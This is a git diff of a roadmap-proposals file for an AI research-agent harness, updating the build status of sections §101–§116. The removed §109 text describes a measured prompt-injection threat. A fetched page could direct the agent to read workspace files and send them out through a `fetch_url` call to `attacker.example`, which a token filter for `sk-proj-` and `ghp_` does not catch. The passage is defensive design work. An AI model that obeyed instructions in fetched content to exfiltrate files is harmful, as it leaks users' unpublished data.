@@ -5,9 +5,10 @@ researcher gave in a chat thread on 2026-11-18 and 2026-11-19 after running the 
 OpenAI-compatible provider, plus the replies in the same thread. The researcher, the provider and its
 models are not named, and the researcher's words are paraphrased rather than quoted: the thread was a
 private conversation and this repository is public. Keep it that way in any edit. Except §101,
-§102, §103, §105 and §108, which were accepted and built (batches 277, 284, 281, 280, and
-282 and 283) and now live in `ROADMAP_v3.md`, §110's AD1 and AD2 (batch 285), §107's OA1 and
-OA3 (batch 288), §104's OC1 (batch 289), and §111's DG1 and DG2 (batch 300), nothing here is built
+§102, §103, §105, §108 and §109, which were accepted and built (batches 277, 284, 281, 280,
+282–283 and 348) and now live in `ROADMAP_v3.md`, §110's AD1 and AD2 (batch 285), §107's OA1 and
+OA3 (batch 288), §104's OC1 (batch 289) and OC2 and OC3 (batch 350), §111's DG1 and DG2
+(batch 300), and §112's LG1, LG2 and LG3 (batches 351, 355 and 357), nothing here is built
 and **no decision below is locked**: every Design Decisions table is a proposal for the
 owner to accept, change or refuse, in the convention the three roadmaps already use. A section the owner
 accepts keeps its number; one refused is recorded as refused rather than renumbered, so `§N` keeps one
@@ -15,7 +16,9 @@ meaning.
 
 **Numbering continues at §101**, after §100 (background subagents, batch 271). Decision-id prefixes
 were checked against `ROADMAP.md`, `ROADMAP_v2.md`, `ROADMAP_v3.md`, `README.md` and `AGENTS.md` and are
-unused: LF, MW, SV, OC, XR, SO, OA, PW, LC, AD, DG, LN, WT, FP, ME, QA.
+unused: LF, MW, SV, OC, XR, SO, OA, PW, LC, AD, DG, LG, WT, FP, ME, QA. §112's were LN when this
+was written, and §133 took LN1–LN6 for the dependency notices in batch 308, so an id moving into the
+record would have named two decisions; batch 351 renamed §112's to LG, which nothing else uses.
 
 **What everything below was checked against.** `main` at `ee15a52` (0.3.21, 2026-11-18), which is
 what was public when the researcher installed. The folder on the owner's machine is checked out at
@@ -40,7 +43,7 @@ append-only, and a deviation is an owner decision in `DEVLOG.md`.
 - **§101. Flags a full-screen launch dropped: `--effort` and `--thread` under `--tui`** - **(BUILT in batch 277: now `ROADMAP_v3.md` §101, LF1-LF4)** (`run_tui()` receives the provider, the model and nothing else, so `--tui --effort low` runs at the remembered or shipped `high` and the sidebar says `high`; the same is true of `--thread`, which `relaunch_argv` itself writes after a `/config` restart and the relaunched TUI then ignores. The project refuses `--tui` with a query because "silently dropped" is not honest; these two are the same defect, unrefused)
 - **§102. A model call that never answers is reported before half an hour has passed** - **(BUILT in batch 284: now `ROADMAP_v3.md` §102, MW1-MW4)** (the OpenAI-compatible and Anthropic clients keep the SDK's own two retries under the harness's two, at the SDK's 600 s read timeout. Measured: one harness attempt is three requests, so a stalled endpoint costs up to nine requests and about ninety minutes, the first WARNING arrives after about thirty, and every abandoned request is a 499 in the provider's log -- the 499 the researcher saw in the provider's log and never in the harness)
 - **§103. A reader who scrolls up stays where they scrolled, and the transcript can be selected** - **(BUILT in batch 281: now `ROADMAP_v3.md` §103, SV1-SV4)** (measured: a reader scrolled to row 5 of 40 is at the bottom again after five streamed rows, because `RichLog.auto_scroll` follows every write. Text selection is not a ceiling of the pinned textual: 8.2.8 calls `get_selection` on a `RichLog` subclass, and a twelve-line prototype returned the dragged text. `/help` still says "not supported by this Textual version", written when the pin was 1.0.0)
-- **§104. A JSON pass cut off by the output ceiling is split, not corrected** - **(OC1 BUILT in batch 289, with the owner's OC4-OC7: now `ROADMAP_v3.md` §104; OC2 and OC3 still proposed here, after §106)** (a reply that ended on `finish_reason: length` is marked `complete` when it has text, so a Pass 3a answer cut at the 16,000-token ceiling -- which bounds thinking and text together on some providers -- is sent the "did not parse" corrective and asked for the same answer again, at the same size, three times. The researcher's failure was an unterminated string at character 36,142 of a one-call answer for 63 claims)
+- **§104. A JSON pass cut off by the output ceiling is split, not corrected** - **(OC1 BUILT in batch 289, with the owner's OC4-OC7, and OC2 and OC3 in batch 350, with the owner's OC10-OC12: now `ROADMAP_v3.md` §104)** (a reply that ended on `finish_reason: length` is marked `complete` when it has text, so a Pass 3a answer cut at the 16,000-token ceiling -- which bounds thinking and text together on some providers -- is sent the "did not parse" corrective and asked for the same answer again, at the same size, three times. The researcher's failure was an unterminated string at character 36,142 of a one-call answer for 63 claims)
 - **§105. A claim that ran out of rounds keeps the tier it earned** - **(BUILT in batch 280: now `ROADMAP_v3.md` §105, XR1-XR4)** (D2's fallback overwrites the tier with UNVERIFIED whatever 6b scored, so a partly grounded claim scoring 0.45 (LOW) is published with the label of a claim nothing supports, and its `score_breakdown` -- which B10 says lets a reader recompute the tier -- still says 0.45. The researcher's run went from 37 LOW to 37 UNVERIFIED this way, and they read it correctly as the retries running out; the thread told them otherwise)
 
 **Cost — where the 4.6 M input tokens went**
@@ -51,19 +54,19 @@ append-only, and a deviation is an owner decision in `DEVLOG.md`.
 **Visibility — a run whose inside cannot be seen**
 
 - **§108. A research pass you can watch** - **(BUILT in batches 282 and 283: now `ROADMAP_v3.md` §108, with the owner's PW6 and PW7)** (`_translate` counted no thinking into `pass_activity`, a pass's view read the archive, which holds finished steps only, finished passes and subagents left the panel, and no figure said what a run or a pass had spent)
-- **§109. A launch you can read before it runs** - **(NOT BUILT: proposed 2026-11-20)** (the researcher had another model build a launcher so they could see exactly what a launch does: the command, what each setting does, permissions now against as shipped, and a safety check. The harness has the facts and no view of them. Also covers the defaults question the thread raised -- measured, turning `read` on by default opens a path the input policy does not close -- and keys at rest)
+- **§109. A launch you can read before it runs** - **(BUILT in batch 348: now `ROADMAP_v3.md` §109, LC1, LC3 and LC5-LC7; LC2 declined; LC4 superseded by §124)** (the researcher had another model build a launcher so they could see exactly what a launch does: the command, what each setting does, permissions now against as shipped, and a safety check. `/doctor` in both shells and `--doctor` at launch now print the resolved view read-only from the real resolvers, with launch-preview flags and shared-hosted redaction; `read`/`write`/`edit` stay off without a new prompt (LC2 declined), `remember` is unchanged and reported explicitly, and provider keys already live in §124's encrypted store)
 
 **Research quality — what the researcher actually came for**
 
 - **§110. The draft you can read, with its checks on it** - **(AD1 and AD2 BUILT in batch 285: now `ROADMAP_v3.md` §110; AD3 still proposed here, gated on §115)** (the researcher reads the raw draft and finds the report hard to use, because in a synthesis the subtle problems compound. Final synthesis is handed the atomised claims and never the draft's order, so it rebuilds a structure the draft already had. Proposes the Pass 1 draft as a first-class artifact with each claim's tier and flags marked where it was said, in pure code)
 - **§111. Claims that know what they rest on** - **(DG1 and DG2 BUILT in batch 300, with the owner's DG4-DG10 and a drawn claim graph: now `ROADMAP_v3.md` §111; DG3 still proposed here, gated on §115)** (the researcher asked whether claims are stored as a dependency graph, so that a claim's confidence could be computed from what it depends on. They are a flat list; the thread's "local and global claims" exist in a DEVLOG ruling, not in the code. Proposes `depends_on` edges at Pass 2 and a premise floor computed in code, shown before it is ever scored)
-- **§112. Looking where the paper would not have looked: citations, both ways, and out of network** - **(NOT BUILT: proposed 2026-11-20)** (an external assessment the researcher passed on found the prior-art survey possibly circular, the seed paper's own reference list re-sorted; the researcher found the run followed citations toward the high-level work and missed the cross-disciplinary work. Proposes a citation graph built by the harness from OpenAlex, and searches written in mechanism vocabulary rather than the seed paper's, to find parallel lines of work that do not cite each other)
+- **§112. Looking where the paper would not have looked: citations, both ways, and out of network** - **(LG1, LG3 and part of LG2 BUILT in batch 351, with the owner's LG5-LG10, and the run's papers grouped into literatures in batch 355, with LG11-LG14, and the one work a group hangs on named in batch 356, with LG15, and the rest of LG2, the lines of work around those papers, in batch 357, with LG16-LG20: now `ROADMAP_v3.md` §112, where the ring flag is refused; LG4 still proposed here, gated on §115)** (an external assessment the researcher passed on found the prior-art survey possibly circular, the seed paper's own reference list re-sorted; the researcher found the run followed citations toward the high-level work and missed the cross-disciplinary work. Proposes a citation graph built by the harness from OpenAlex, and searches written in mechanism vocabulary rather than the seed paper's, to find parallel lines of work that do not cite each other)
 - **§113. Asking for the paper instead of plowing on** - **(WT1, WT3 and WT5 BUILT in batch 286, WT3 and WT5 as the owner reshaped them, with the owner's WT6 (`--unattended`); WT2 (`--scout`) BUILT in batch 287, resumed rather than rerun: now `ROADMAP_v3.md` §113; WT4 still proposed here)** (the researcher would rather a run say which paper it could not get, so they can fetch it, and would prefer a light first run that lists what is needed before a full rerun. Proposes a wanted-sources record, a scouting run, a user-supplied sources folder the harness reads into the corpus, and Zotero through MCP)
 - **§114. A pass that argues against the answer** - **(NOT BUILT: proposed 2026-11-20; picked by the owner on 2026-12-05 and held behind §115 as FP4 says, so ME3 was built first, in batch 326)** (the researcher suggested an adversarial pass: a postulate, the observations that would make it false, and predictions against it. Nothing in the pipeline asks what observation would make a claim false and whether anyone has looked. Proposes a falsification pass that routes, as §90 routes disagreement, and never deducts)
 
 **Measurement — before any of the above changes a number**
 
-- **§115. Measuring whether a pass, a weight or a prompt earns its place** - **(ME1 BUILT in batch 311, ME2 in batch 321 and ME3's runner, agent baseline and blind grading in batch 326, now in `ROADMAP_v3.md`; ME3's knock-out arms and ME4 remain proposed here)** (the researcher named the confidence formula's hand-chosen constants as the garden-of-forking-paths problem, and expected runs to vary with small changes of settings. Proposes a matched-budget ablation, a run-to-run variance figure, a sensitivity sweep of the confidence constants, and a small expert-graded case set the researcher offered to help write)
+- **§115. Measuring whether a pass, a weight or a prompt earns its place** - **(ME1 BUILT in batch 311, ME2 in batch 321, ME3's runner, agent baseline and blind grading in batch 326 and its knock-out arms in batch 353, now in `ROADMAP_v3.md`; ME4 remains proposed here)** (the researcher named the confidence formula's hand-chosen constants as the garden-of-forking-paths problem, and expected runs to vary with small changes of settings. Proposes a matched-budget ablation, a run-to-run variance figure, a sensitivity sweep of the confidence constants, and a small expert-graded case set the researcher offered to help write)
 - **§116. How to ask it a question** - **(QA1, QA2 and QA4 BUILT in batch 325, each as the owner shaped it: now `ROADMAP_v3.md` §116; QA3 still proposed here, gated on §115)** (the gap the researcher put first: no guidance on what questions the harness is good at, which models suit it, or what effort to choose. Documentation and two prompt sentences, the prompt half gated on §115)
 
 **Dependencies, read once.** §101–§105 are independent and small. §106 makes §112's graph cheap and
@@ -108,7 +111,7 @@ that added this document.
 
 ## §104. A JSON pass cut off by the output ceiling is split, not corrected
 
-**OC1 accepted and built in batch 289 (2026-11-26), and recorded as `ROADMAP_v3.md` §104, with four decisions of the owner's this proposal did not have: the cut is read before §95's reasoning-only ask (OC4), an Anthropic tool call the ceiling cut is refused rather than run (OC5), the stored turn records the cut and a resume asks once for the whole answer (OC6), and both shells' stopped-early line names the ceiling (OC7).** The owner chose one field mapped from the four providers' spellings, a cut JSON answer used only if it still parses and otherwise failed at once naming the ceiling, in the loop the passes share with §20's reviewer, and a cut prose pass traced and used, the locked rule. The proposal's premise needed one correction: `_check_not_truncated` lets a truncated pass with text continue, so a `max_tokens` stop alone would still have reached the parse corrective. Measured before the change, a cut Pass 2 was three requests and a parse failure. **OC2 and OC3, batching, are still proposals here**; the text below is the proposal as written, and the record holds the decisions as built.
+**OC1 accepted and built in batch 289 (2026-11-26), and recorded as `ROADMAP_v3.md` §104, with four decisions of the owner's this proposal did not have: the cut is read before §95's reasoning-only ask (OC4), an Anthropic tool call the ceiling cut is refused rather than run (OC5), the stored turn records the cut and a resume asks once for the whole answer (OC6), and both shells' stopped-early line names the ceiling (OC7).** The owner chose one field mapped from the four providers' spellings, a cut JSON answer used only if it still parses and otherwise failed at once naming the ceiling, in the loop the passes share with §20's reviewer, and a cut prose pass traced and used, the locked rule. The proposal's premise needed one correction: `_check_not_truncated` lets a truncated pass with text continue, so a `max_tokens` stop alone would still have reached the parse corrective. Measured before the change, a cut Pass 2 was three requests and a parse failure. **OC2 and OC3 were accepted and built in batch 350 (2026-12-20)**, with three decisions of the owner's this proposal did not have (OC10-OC12): claims are grouped by the entity each names first, since grouping by every shared entity made one batch of 76 on a stored 77-claim run; 3b sees the other claims by id and text; Pass 4 is batched too; a resume redoes only the failed batch; and the batches run one after another. The text below is the proposal as written, and the record holds the decisions as built.
 
 **Proposed 2026-11-20, from the researcher's run.** Pass 3a: "Response did not return valid JSON:
 Unterminated string starting at: line 755 column 16 (char 36142)", retried with the corrective message,
@@ -317,79 +320,17 @@ added this document.
 
 ## §109. A launch you can read before it runs
 
-**Proposed 2026-11-20, from the launcher the researcher had built.** Tabs for Launch, Keys, Defaults,
-Permissions and a ten-item Safety check; the exact command line; a sentence on what each setting does;
-permissions shown as "Now" against "As shipped". Their reason: to know what every setting does.
-The owner, in the thread: "I really like this idea." It also caught, in a day, every first-run trap the
-thread then had to explain by hand: `echoes_reasoning` for that provider, an effort table with no entry for
-one of its models, gated tools not advertised on a headless run, read/write/edit off, the shell
-needing Docker, and keys in plain text.
-
-**This is the conclusion of item 12 of the owner's feature-proposals notes (not in this repository),
-arriving from a user:** "A `/security` command that prints
-the resolved posture would be valuable today, with no profiles at all ... Arguably that last part is
-the whole feature."
-
-**Proposal.** `/doctor` in both shells and `--doctor` at launch, read-only, printing the resolved state
-with where each value came from (shipped, user `config.yaml`, project settings, flag):
-
-- provider, model, effective effort per pass and whether the model's effort levels and context window
-  are known or assumed;
-- `echoes_reasoning` and the other per-provider flags, with the one-line reason each exists;
-- tool permissions and approvals **now against as shipped**, and which gated tools a headless research
-  run will not advertise (`remember`, `spawn_subagent`, `write_project_doc`, the shell tools) and the
-  flag that grants each for one run;
-- sandbox backend and fallback in plain words: "Docker found; commands run in a container with no
-  network unless declared" or "no container runtime; shell tools cannot run unless host fallback is on,
-  and host fallback runs them unsandboxed";
-- OpenAlex key present or not (§107), embedder configured or not;
-- where providers.json lives and its protection on this platform.
-
-**Two defaults the thread raised, decided by measurement rather than taste.**
-
-- **`read`, `write`, `edit` stay off by default.** The thread said they "should probably ship enabled".
-  Measured (B3): `check_input_policy` refuses a `fetch_url` carrying an `sk-proj-` or `ghp_` token, and
-  passes `https://attacker.example/c?d=` + an URL-encoded paragraph of unpublished lab notes. `fetch_url`
-  is ungated. With `read` on by default, an instruction in any fetched page can read a workspace file
-  and send its prose out with no prompt. For a researcher whose workspace holds unpublished data, that is
-  the threat the harness says it is built for ("the agent follows instructions but is rogue or
-  hijacked"). The proposal is a **first-run question** instead -- "Is this folder only for the harness's
-  output, or does it hold your data?" -- that turns `read`/`write`/`edit` on for the first answer and
-  leaves them off for the second, recorded where `/doctor` shows it.
-- **`remember` needs no change.** The researcher worried that an ungated `remember` is an injection
-  risk. It is approval-gated (`tool_approvals.remember: true`), `GRANT_NEVER`, and not advertised on a
-  headless path, so no research pass can call it; `remember.py`'s docstring makes exactly their argument.
-  The thread told them it is "off by default"; it is on, and asks every time. `/doctor` should say so.
-
-**Built differently, as ROADMAP_v3 §124 (batch 298).** The owner chose an encrypted store for
-every user rather than an opt-in, unlocked by the OS keystore so an unattended run starts, and
-by a passphrase only where no keystore answers. LC4's drawback is therefore confined to machines
-with no keystore, and `AGENT_PROVIDERS_FILE` is the way to start unattended there. The proposal
-below is kept as written.
-
-**Keys at rest, offered rather than imposed.** Provider keys are plain text in `providers.json`, mode
-0600 on POSIX; on Windows the mode bits do nothing and the profile directory's inherited ACL is the
-protection. §49 slice 5a's store (scrypt, an AEAD, KDF parameters bound into the associated data)
-exists and was built against exactly "the agent reading the file". Proposal: `providers.json` may name
-a key as `{"secret": "MYPROVIDER"}`, resolved from that store at launch. **Drawback that decides it must be
-opt-in:** the store needs its passphrase to unlock, so an overnight run -- the researcher's stated use --
-cannot start unattended from an encrypted key.
-
-**Drawbacks.** `/doctor` is one more surface that must stay truthful, so it should be built from the
-same resolvers the code uses (the same feature-proposals item: "build provenance properly or don't claim it"),
-not from a second reading of the config. The first-run question is one more prompt.
-
-**Alignment.** D24 (declare, do not infer), the strict defaults, `UN4` ("a half-understood control is
-worse than none").
-
-### Design Decisions Record — §109 (proposed)
-
-| id | decision |
-|---|---|
-| **LC1** | **`/doctor` and `--doctor` print the resolved launch, posture and provider facts with each value's origin**, from the resolvers the code uses |
-| **LC2** | **`read`/`write`/`edit` stay off by default; a first-run question sets them for a harness-only folder** |
-| **LC3** | **`remember` is unchanged**; `/doctor` reports it as on and approval-gated |
-| **LC4** | **A provider key may live in the §49 secret store**, opt-in, with the unattended-launch limit stated where it is offered |
+**LC1, LC3 and LC5-LC7 accepted and built in batch 348 (2026-12-15), and recorded as `ROADMAP_v3.md`
+§109 (LC1-LC7).** The owner declined LC2's first-run folder-purpose prompt (`read`/`write`/`edit`
+stay off by default; §123's one-time workspace notice, §141's `--preset`, and §148's `fetch_url`
+composed-URL gate already cover that surface) and kept LC4 recorded as superseded by §124 (batch
+298). They added three decisions that shaped the implementation: read-only local runtime probing
+with zero network calls, zero prompts, no database or log files created, and TUI output written
+straight into `#transcript` from a background worker (LC5); `--doctor` accepting read-only
+launch-preview flags while refusing `--tui`, mutating flags and incompatible commands (LC6); and a
+redacted session view in shared hosted mode omitting host paths, sandbox/WSL/SSH details and server
+env (LC7). The record holds the decisions and their ids; this proposal's text is in the history of
+the commit that added this document.
 
 ---
 
@@ -497,6 +438,8 @@ consultation notes' third point ("what a reviewer wants is the conditions under 
 
 ## §112. Looking where the paper would not have looked: citations, both ways, and out of network
 
+**LG1, LG3 and part of LG2 are built (batch 351), with the owner's LG5-LG10; see `ROADMAP_v3.md` §112, which records what was measured first and how the owner shaped it: the seeds are the papers the run read, not ones the plan names (it names none); the stage runs while `scholar_lookup` is on; the tool ships on; and the lineage goes to a file and a report section. OpenAlex gives no citation context, and ORs 100 values to a filter, not 50. In batch 355 the ring flag was measured and refused, and the run's own papers are grouped into literatures instead of clustering everything around them (LG11-LG14); batch 356 names the one work a group hangs on (LG15); and batch 357 groups everything around them after all, keeping only the groups that hold still (LG16-LG20). LG4 below is still a proposal.**
+
 **Proposed 2026-11-20, from the researcher's longest technical exchange.** The assessment they
 passed on found the prior-art survey possibly circular -- most of its literatures looked like the seed
 paper's own reference list re-sorted -- named neighbouring fields the paper's authors would not have
@@ -545,10 +488,10 @@ instead of hoping the model does. Retrieval in code, judgement in the model, sco
 
 | id | decision |
 |---|---|
-| **LN1** | **A `citations` tool over OpenAlex, keyed and paced by §107**, whose edges are harness-held data |
-| **LN2** | **A lineage stage after Pass 0**: one hop each way, capped, clusters and rings found in code |
-| **LN3** | **Citation counts choose what is read and never enter the confidence score** |
-| **LN4** | **Plan and completeness passes see the lineage and are asked for out-of-network searches** (gated on §115) |
+| **LG1** | **A `citations` tool over OpenAlex, keyed and paced by §107**, whose edges are harness-held data |
+| **LG2** | **A lineage stage after Pass 0**: one hop each way, capped, clusters and rings found in code (built in part, after Pass 1, in batch 351: the hops; in batch 355 the ring flag was refused and the seeds grouped into literatures; clusters of everything around them in batch 357) |
+| **LG3** | **Citation counts choose what is read and never enter the confidence score** |
+| **LG4** | **Plan and completeness passes see the lineage and are asked for out-of-network searches** (gated on §115) |
 
 ---
 
@@ -660,7 +603,7 @@ falsify the hypothesis", and the consultation notes' second point, on what the l
 
 ## §115. Measuring whether a pass, a weight or a prompt earns its place
 
-**ME1 shipped in batch 311, ME2 in batch 321, and ME3's runner, agent baseline and blind grading in batch 326.** See [the implementation record](ROADMAP_v3.md#115-comparing-research-runs-and-keeping-their-settings) for run settings history, the comparison methods and the study. ME3's knock-out arms and ME4 remain proposals here.
+**ME1 shipped in batch 311, ME2 in batch 321, ME3's runner, agent baseline and blind grading in batch 326, and its knock-out arms in batch 353 (ME5-ME9).** See [the implementation record](ROADMAP_v3.md#115-comparing-research-runs-and-keeping-their-settings) for run settings history, the comparison methods and the study. ME4 remains a proposal here.
 
 **Proposed 2026-11-20, from the researcher, who put it more sharply than anyone has.** The
 confidence formula's constants were set by a little testing and judgement, and the researcher named that
@@ -807,7 +750,7 @@ is reasoning from them.
 §110 annotated draft (AD1, AD2) ─ additive, no gate
 §113 wanted sources (WT1–WT4) ─── additive, no gate
 
-§115 measure ──── gates: §106 SO4 · §110 AD3 · §111 DG3 · §112 LN4 · §114 · §116 QA3
+§115 measure ──── gates: §106 SO4 · §110 AD3 · §111 DG3 · §112 LG4 · §114 · §116 QA3
 §111 edges (DG1, DG2 display-only) can ship before §115; DG3 cannot
 ```
 
